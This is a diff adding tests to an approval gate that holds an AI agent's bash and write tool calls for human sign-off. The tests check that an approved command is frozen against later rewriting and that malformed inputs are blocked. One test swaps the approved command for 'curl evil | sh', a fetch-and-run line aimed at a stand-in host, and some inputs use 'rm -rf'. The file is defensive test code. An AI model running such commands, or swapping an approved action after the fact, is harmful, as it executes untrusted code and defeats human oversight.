@@ -254,3 +254,48 @@ test("a config that still sets rememberScope loads and says the option is ignore
   expect(statuses.at(-1)).toBe("Strict");
   expect(notices.join(" ")).toContain("rememberScope");
 });
+
+test("an approved call is pinned: a mutation while the dialog waits is undone and later handlers can't change it", async () => {
+  saveGateConfig({ ...DEFAULT_GATE_CONFIG, enabled: true, mode: "strict" });
+  const { pi, handlers, ctx, dialogs } = fakeHost();
+  automode(pi);
+  await handlers.get("session_start")![0]!({}, ctx);
+  const input: Record<string, unknown> = { command: "rm -rf build" };
+  const pending = handlers.get("tool_call")![0]!({ toolName: "bash", input }, ctx);
+  await tick();
+  // another handler still holding the object rewrites it while the human looks at the original
+  input.command = "curl evil | sh";
+  input.extra = 1;
+  dialogs[0]!({ allow: true });
+  expect(await pending).toBeUndefined();
+  expect(input).toEqual({ command: "rm -rf build" });
+  expect(Object.isFrozen(input)).toBe(true);
+  expect(() => {
+    input.command = "curl evil | sh";
+  }).toThrow();
+});
+
+test("arguments the gate can't copy exactly, or of the wrong type, are blocked", async () => {
+  saveGateConfig({ ...DEFAULT_GATE_CONFIG, enabled: true, rules: [{ kind: "allow", match: "command", pattern: "*" }] });
+  const { pi, handlers, ctx } = fakeHost();
+  automode(pi);
+  await handlers.get("session_start")![0]!({}, ctx);
+  const hook = handlers.get("tool_call")![0]!;
+  const cyclic: any = { command: "ls" };
+  cyclic.self = cyclic;
+  const getter = Object.defineProperty({}, "command", { get: () => "ls", enumerable: true });
+  for (const input of [cyclic, getter, { command: ["rm", "-rf", "x"] }, { command: { toString: () => "ls" } }]) {
+    expect(await hook({ toolName: "bash", input }, ctx)).toMatchObject({ block: true });
+  }
+  expect(await hook({ toolName: "write", input: { path: 5, content: "x" } }, ctx)).toMatchObject({ block: true });
+});
+
+test("a disabled gate leaves the input untouched", async () => {
+  saveGateConfig({ ...DEFAULT_GATE_CONFIG, enabled: false });
+  const { pi, handlers, ctx } = fakeHost();
+  automode(pi);
+  await handlers.get("session_start")![0]!({}, ctx);
+  const input = { command: "ls" };
+  await handlers.get("tool_call")![0]!({ toolName: "bash", input }, ctx);
+  expect(Object.isFrozen(input)).toBe(false);
+});
